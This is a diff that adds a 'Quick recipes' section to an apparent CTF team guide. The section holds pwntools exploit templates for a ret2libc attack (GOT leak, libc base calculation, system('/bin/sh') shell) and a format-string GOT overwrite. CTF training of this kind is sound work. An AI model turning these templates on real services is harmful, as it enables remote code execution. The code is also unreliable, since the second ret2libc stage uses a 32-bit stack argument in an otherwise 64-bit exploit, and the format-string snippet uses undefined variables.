@@ -125,6 +125,37 @@ string" in the description.</p>
 <li>Write the exploit from the pwn template:
    <code>~/ctf/templates/pwn_template.py</code>.</li>
 </ol>
+<h2 id="quick-recipes">Quick recipes</h2>
+<p>Start every exploit from the template:
+<code>~/ctf/templates/pwn_template.py</code> (copy it into your events folder first).</p>
+<p><strong>ret2libc</strong> (checksec says NX on, binary is dynamically linked, libc
+provided with the challenge) — two rounds, one leak, one shell:</p>
+<div class="codehilite"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="n">e</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./chall'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./libc.so.6'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">r</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+
+<span class="c1"># round 1: leak puts by returning to puts@plt, then back to main</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">e</span><span class="p">);</span> <span class="n">rop</span><span class="o">.</span><span class="n">puts</span><span class="p">(</span><span class="n">e</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">]);</span> <span class="n">rop</span><span class="o">.</span><span class="n">main</span><span class="p">()</span>
+<span class="n">r</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">flat</span><span class="p">({</span><span class="n">OFFSET</span><span class="p">:</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">()}))</span>
+<span class="n">leak</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">r</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'</span><span class="se">\0</span><span class="s1">'</span><span class="p">))</span>
+<span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">leak</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">]</span>
+
+<span class="c1"># round 2: system('/bin/sh') — payload offset is the SAME one plus the</span>
+<span class="c1"># extra words you pushed, or just return to main again and use OFFSET</span>
+<span class="n">binsh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">'/bin/sh</span><span class="se">\0</span><span class="s1">'</span><span class="p">))</span>
+<span class="n">r</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">flat</span><span class="p">({</span><span class="n">OFFSET</span><span class="p">:</span> <span class="n">p</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">'system'</span><span class="p">])</span> <span class="o">+</span> <span class="n">p</span><span class="p">(</span><span class="mh">0xdeadbeef</span><span class="p">)</span> <span class="o">+</span> <span class="n">p</span><span class="p">(</span><span class="n">binsh</span><span class="p">)}))</span>
+<span class="n">r</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+</code></pre></div>
+
+<p><strong>Format string</strong> (your input is printed back with no format argument):</p>
+<div class="codehilite"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="c1"># find the offset first: feed AAAA-%p-%p... and count where 0x41414141 appears</span>
+<span class="c1"># then let pwntools build the write:</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span><span class="n">OFFSET</span><span class="p">,</span> <span class="p">{</span><span class="n">e</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="s1">'exit'</span><span class="p">]:</span> <span class="n">e</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">'main'</span><span class="p">]})</span>
+<span class="n">r</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>          <span class="c1"># arbitrary write, no manual %n math</span>
+</code></pre></div>
+
 <h2 id="your-tools">Your tools</h2>
 <table>
 <thead>
